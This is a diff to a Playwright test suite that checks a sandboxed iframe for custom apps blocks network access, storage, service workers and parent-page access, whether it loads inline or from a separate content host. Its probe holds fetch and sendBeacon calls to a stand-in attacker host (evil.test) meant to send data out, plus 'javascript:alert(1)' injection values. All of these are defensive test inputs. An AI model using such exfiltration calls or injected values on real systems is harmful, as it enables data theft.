@@ -3,12 +3,15 @@ import { readFile } from "node:fs/promises";
 import test from "node:test";
 import { chromium, type Browser, type Page } from "playwright-core";
 import { buildApp } from "../app-studio/bundle.js";
+import { contentOrigin, frameDocument } from "../app-studio/kit.js";
 
 // The frame a custom app runs in (docs/architecture/app-studio.md, "The frame"): real Chrome, the real kit, the real
 // host library and a real build. What matters here is what the app cannot do, whatever its code tries.
 const publicFile = (file: string) => readFile(new URL(`../../${file}`, import.meta.url), "utf8");
 const APP = "capp_0123456789ab";
 const ORG = "org_1";
+// The content host: a separate site that serves the frame's document and nothing else ("The content host").
+const CONTENT = "http://content.test";
 
 const MAIN = `import { fm, ui } from "firstmate";
 import { probe } from "./probe.js";
@@ -27,6 +30,7 @@ const PROBE = `export async function probe() {
   const out = {};
   const attempt = async (name, run) => { try { out[name] = await run(); } catch (error) { out[name] = "blocked: " + (error && error.name || "error"); } };
   await attempt("fetch_host", async () => { await fetch("http://host.test/secret"); return true; });
+  await attempt("fetch_content", async () => { await fetch("http://content.test/frame/v1/shell.html", { mode: "no-cors" }); return true; });
   await attempt("fetch_other", async () => { await fetch("http://evil.test/collect?x=1", { mode: "no-cors" }); return true; });
   await attempt("xhr", () => new Promise((resolve) => { const x = new XMLHttpRequest(); x.onload = () => resolve(true); x.onerror = () => resolve("blocked: network"); x.open("GET", "http://host.test/secret"); x.send(); }));
   await attempt("beacon", () => navigator.sendBeacon("http://evil.test/beacon", "x") ? "queued" : "blocked: refused");
@@ -37,6 +41,8 @@ const PROBE = `export async function probe() {
   await attempt("frame", () => new Promise((resolve) => { const node = document.createElement("iframe"); node.onload = () => resolve("loaded"); node.src = "http://evil.test/frame.html"; document.body.append(node); setTimeout(() => resolve("blocked: no load"), 400); }));
   await attempt("cookie", () => document.cookie || "empty");
   await attempt("local_storage", () => { localStorage.setItem("a", "b"); return true; });
+  await attempt("service_worker", async () => { await navigator.serviceWorker.register("/sw.js"); return true; });
+  await attempt("cache_storage", async () => { await caches.open("x"); return true; });
   await attempt("indexed_db", () => new Promise((resolve, reject) => { const request = indexedDB.open("x"); request.onsuccess = () => resolve(true); request.onerror = () => reject(request.error); }));
   await attempt("parent_document", () => window.parent.document.title || true);
   await attempt("parent_session", () => window.parent.PlatformAPI ? true : "nothing");
@@ -49,6 +55,8 @@ const PROBE = `export async function probe() {
   window.parent.postMessage({ t: "call", id: 1, op: "ui.toast", args: { message: "forged" } }, "*");
   window.parent.postMessage({ fm: "init" }, "*");
   await attempt("undeclared", async () => { await fm.data.read("payroll.records"); return true; });
+  // Not an attempt: what the frame is. "null" means it has no origin, wherever its document was loaded from.
+  out.origin = String(self.origin);
   return out;
 }
 `;
@@ -65,6 +73,8 @@ const HOST_PAGE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><t
   window.__APP = { orgId: "${ORG}" };
   window.toasts = [];
   window.live = [];
+  window.origins = [];
+  window.addEventListener("message", (event) => window.origins.push(event.origin));
   window.PlatformUI = { showToast: (title, message) => window.toasts.push(message), confirm: async () => true, alert: async () => {}, prompt: async () => "typed" };
   window.PlatformRealtime = { subscribe: (org, prefix, handler) => { window.live.push({ prefix, handler }); return () => {}; } };
   window.PlatformAPI = { baseUrl: () => location.origin + "/v1/platform", request: async (url, options = {}) => {
@@ -76,17 +86,29 @@ const HOST_PAGE = `<!doctype html><html lang="en"><head><meta charset="utf-8"><t
 </script>
 <script src="/libraries/app-host/app-host.js"></script></body></html>`;
 
-type Seen = { reads: any[]; writes: any[]; sessions: number; outside: string[] };
-async function open(browser: Browser, files: Record<string, string>, options: { channel?: string } = {}): Promise<{ page: Page; seen: Seen; setVersion: (version: number) => void }> {
+type Seen = { reads: any[]; writes: any[]; sessions: number; outside: string[]; content: string[] };
+/** `frameOrigin` is what the server names as the content host ("" is off); `content` is how that host behaves. */
+type OpenOptions = { channel?: string; frameOrigin?: string; content?: "shell" | "refused" | "error_page"; offline?: boolean };
+async function open(browser: Browser, files: Record<string, string>, options: OpenOptions = {}): Promise<{ page: Page; seen: Seen; setVersion: (version: number) => void }> {
   const built = await buildApp(Object.entries(files).map(([path, content]) => ({ path, encoding: "utf8" as const, content })));
   assert.equal(built.ok, true, JSON.stringify(built.diagnostics));
   const bundle = built.bundle!;
-  const seen: Seen = { reads: [], writes: [], sessions: 0, outside: [] };
+  const seen: Seen = { reads: [], writes: [], sessions: 0, outside: [], content: [] };
   let version = 1;
   const page = await browser.newPage({ viewport: { width: 1200, height: 800 } });
+  if (options.offline) await page.addInitScript(`Object.defineProperty(Navigator.prototype, "onLine", { get() { return false; } });`);
   const json = (route: Parameters<Parameters<Page["route"]>[1]>[0], body: unknown, status = 200) => route.fulfill({ status, contentType: "application/json", body: JSON.stringify(body) });
   await page.route("**/*", async (route) => {
     const url = new URL(route.request().url());
+    if (url.origin === CONTENT) {
+      // Every request that reaches the content host is counted, whoever made it. It answers one address, as the real
+      // one does (the route's own headers, policy included), and nothing else.
+      seen.content.push(url.pathname + url.search);
+      if (options.content === "refused") return route.abort("connectionrefused");
+      const shell = options.content === "error_page" || url.pathname !== "/frame/v1/shell.html" || url.search ? null : frameDocument("1");
+      if (!shell) return route.fulfill({ status: 404, contentType: "text/html", body: "<html><body><h1>404 Not Found</h1></body></html>" });
+      return route.fulfill({ status: 200, contentType: "text/html; charset=utf-8", headers: shell.headers, body: shell.body });
+    }
     if (url.hostname !== "host.test") {
       // The kit carries its own fonts and icons, so the host itself has no reason to reach outside either.
       seen.outside.push(url.href);
@@ -104,7 +126,7 @@ async function open(browser: Browser, files: Record<string, string>, options: { 
       seen.sessions += 1;
       return json(route, { ok: true, session: { app: { id: APP, title: "Probe", icon: "fa-flask", color: "#123456" }, channel: url.searchParams.get("channel"), version, commit_id: "c_1", built: true, kit: "1", bundle_hash: bundle.hash, surfaces: [],
         media: false, viewer: { id: "u_1", name: "Vera Viewer", email: "vera@example.test", branch_id: "default" }, organization: { id: ORG, name: "Acme Roofing" }, permissions: { approve: true },
-        operations: [{ id: "company-profile.profile", kind: "data", effect: "read", allowed: true }, { id: "work.todos.create", kind: "action", effect: "write", allowed: true }], diagnostics: [] } });
+        operations: [{ id: "company-profile.profile", kind: "data", effect: "read", allowed: true }, { id: "work.todos.create", kind: "action", effect: "write", allowed: true }], diagnostics: [], frame_origin: options.frameOrigin || "" } });
     }
     if (path === `${base}/runtime/${APP}/bundle`) return json(route, { ok: true, bundle: { hash: bundle.hash, kit: "1", js: bundle.js, css: bundle.css, assets: bundle.assets, entries: bundle.entries } });
     if (path === `${base}/runtime/${APP}/read`) {
@@ -131,11 +153,15 @@ test.after(async () => { await browser?.close(); });
 const FILES = { "app.json": JSON.stringify({ manifest: 1, kit: "1", surfaces: { portal_tab: { entry: "src/main.js" } }, data: ["company-profile.profile"], actions: ["work.todos.create"], styles: ["styles/app.css"] }),
   "src/main.js": MAIN, "src/probe.js": PROBE, "styles/app.css": STYLE };
 
-test("a custom app runs in a frame that has no session, no storage, no network and no way out", async () => {
-  const { page, seen } = await open(browser, FILES);
+// The same test for both places the frame's document can come from: the page's own copy (`srcdoc`, always there) and
+// the content host (`src`, when the server names one). Nothing an app can or cannot do may depend on which it was.
+for (const source of ["inline", "host"] as const) test(`a custom app runs in a frame that has no session, no storage, no network and no way out (${source === "host" ? "document from the content host" : "document from the page"})`, async () => {
+  const { page, seen } = await open(browser, FILES, source === "host" ? { frameOrigin: CONTENT, content: "shell" } : {});
   const frame = page.frameLocator(`iframe[data-fm-app="${APP}"]`);
   await frame.locator("#done").waitFor({ timeout: 20000 });
   assert.equal(await page.locator("iframe").getAttribute("sandbox"), "allow-scripts", "no origin: allow-same-origin is never given");
+  assert.deepEqual([await page.locator("iframe").getAttribute("data-fm-frame"), await page.locator("iframe").getAttribute("src"), (await page.locator("iframe").getAttribute("srcdoc")) === null],
+    source === "host" ? ["host", `${CONTENT}/frame/v1/shell.html`, true] : ["inline", null, false]);
   assert.equal(await frame.locator("#name").textContent(), "Acme Roofing", "data arrives through the host, as the signed-in person");
 
   const probe = seen.writes.find((write) => write.request.op === "storage.set")?.request.value as Record<string, unknown>;
@@ -145,10 +171,16 @@ test("a custom app runs in a frame that has no session, no storage, no network a
   const through = Object.entries(probe).filter(([, value]) => value === true).map(([name]) => name);
   assert.deepEqual(through, [], `nothing got through: ${JSON.stringify(probe)}`);
   await page.waitForTimeout(600);
-  for (const name of ["fetch_host", "fetch_other", "xhr", "websocket", "image", "script", "stylesheet", "cookie", "local_storage", "parent_document", "eval", "new_function", "undeclared"]) {
+  for (const name of ["fetch_host", "fetch_content", "fetch_other", "xhr", "websocket", "image", "script", "stylesheet", "cookie", "local_storage", "service_worker", "cache_storage", "indexed_db", "parent_document", "eval", "new_function", "undeclared"]) {
     assert.match(String(probe[name]), /^blocked|^empty$|^nothing$/, `${name}: ${probe[name]}`);
   }
+  assert.equal(probe.origin, "null", "the frame has no origin, so it has nothing of the content host's or the page's");
   assert.deepEqual(seen.outside, [], "no request left the frame for anywhere but the host's own gateway calls");
+  // The content host saw the one request that loaded the document, and nothing from the app.
+  assert.deepEqual(seen.content, source === "host" ? ["/frame/v1/shell.html"] : [], "the app reached the content host no more than any other site");
+  // What the frame posts at the page (the probe forges two messages) comes from no origin and is never read: the
+  // host listens only on the port it made.
+  assert.deepEqual([...new Set(await page.evaluate(() => (window as any).origins as string[]))], ["null"]);
   assert.equal(page.url(), "http://host.test/", "the page around the app was not navigated");
   assert.equal(page.context().pages().length, 1, "no window was opened");
   assert.deepEqual(await page.evaluate(() => (window as any).toasts), [], "a message that did not come over the kit's port does nothing");
@@ -175,6 +207,60 @@ test("a custom app runs in a frame that has no session, no storage, no network a
   assert.equal(await frame.locator("#icon").evaluate((node) => getComputedStyle(node, "::before").content.codePointAt(1)), 0xf005);
   assert.equal(await frame.locator("#icon").evaluate(() => document.fonts.check('900 16px "Font Awesome 6 Free"', "")), true);
   await page.close();
+});
+
+test("the frame falls back to the page's own copy when the content host is off, unreachable, wrong or the page is offline", async () => {
+  const done = (page: Page) => page.frameLocator(`iframe[data-fm-app="${APP}"]`).locator("#done").waitFor({ timeout: 20000 });
+  const started = async (options: OpenOptions) => {
+    const opened = await open(browser, FILES, options);
+    await done(opened.page);
+    return { ...opened, source: await opened.page.locator("iframe").getAttribute("data-fm-frame"), frames: await opened.page.locator("iframe").count() };
+  };
+  const again = async (page: Page, online: boolean) => {
+    await page.evaluate((back) => { if (back) window.dispatchEvent(new Event("online")); (window as any).handle.reload(); }, online);
+    await page.waitForFunction(() => !document.querySelector(".fm-app-host-note")?.hasAttribute("hidden"));
+    await done(page);
+  };
+  // Unreachable: the app still starts, from srcdoc, and the page does not ask that host again for the next frame.
+  const refused = await started({ frameOrigin: CONTENT, content: "refused" });
+  assert.deepEqual([refused.source, refused.frames, refused.seen.content], ["inline", 1, ["/frame/v1/shell.html"]]);
+  await again(refused.page, false);
+  assert.deepEqual([await refused.page.locator("iframe").getAttribute("data-fm-frame"), refused.seen.content.length], ["inline", 1], "a host that just failed is left alone for a while");
+  // It is tried again once the browser says the connection is back.
+  await again(refused.page, true);
+  assert.equal(refused.seen.content.length, 2);
+  assert.deepEqual(refused.seen.outside, []);
+  await refused.page.close();
+
+  // Something answers at that address but it is not the shell (an error page, a captive portal): it gets one end of an
+  // empty channel and nothing else, and the app runs from the page's copy.
+  const wrong = await started({ frameOrigin: CONTENT, content: "error_page" });
+  assert.deepEqual([wrong.source, wrong.frames, wrong.seen.content], ["inline", 1, ["/frame/v1/shell.html"]]);
+  await wrong.page.close();
+
+  // Offline: the content host is not asked at all, so an app opens as fast as it did before there was one.
+  const offline = await started({ frameOrigin: CONTENT, content: "shell", offline: true });
+  assert.deepEqual([offline.source, offline.seen.content], ["inline", []]);
+  await offline.page.close();
+
+  // The setting is only ever a bare origin of another site: the page's own, or anything with a path, counts as off.
+  for (const frameOrigin of ["", "http://host.test", `${CONTENT}/frame`, "javascript:alert(1)", "content.test"]) {
+    const off = await started({ frameOrigin, content: "shell" });
+    assert.deepEqual([off.source, off.seen.content, off.seen.outside], ["inline", [], []], `"${frameOrigin}" is not used`);
+    await off.page.close();
+  }
+});
+
+test("the content host's document carries the frame's policy, and the setting is a bare https origin or nothing", () => {
+  const frame = frameDocument("1")!;
+  const policy = frame.headers["Content-Security-Policy"]!;
+  for (const rule of ["sandbox allow-scripts;", "default-src 'none'", "connect-src 'none'", "frame-src 'none'", "form-action 'none'", "base-uri 'none'"]) assert.ok(policy.includes(rule), rule);
+  assert.equal(/allow-same-origin|allow-top-navigation|allow-popups|allow-forms/.test(policy), false, "the header gives the frame nothing the attribute does not");
+  assert.match(frame.headers["Cache-Control"]!, /^public, max-age=(300|31536000, immutable)$/, "a draft kit is kept briefly, a frozen one for good");
+  assert.equal(frameDocument("99"), null);
+  assert.equal(frameDocument("../1"), null);
+  assert.deepEqual(["https://1m8usercontent.com", "https://1m8usercontent.com/", " https://Content.Example ", "", "http://1m8usercontent.com", "https://1m8usercontent.com/frame", "https://user@1m8usercontent.com", "1m8usercontent.com", "javascript:alert(1)"].map((value) => contentOrigin(value)),
+    ["https://1m8usercontent.com", "https://1m8usercontent.com", "https://content.example", "", "", "", "", "", ""]);
 });
 
 test("a published app offers its new version; a development frame follows the files", async () => {
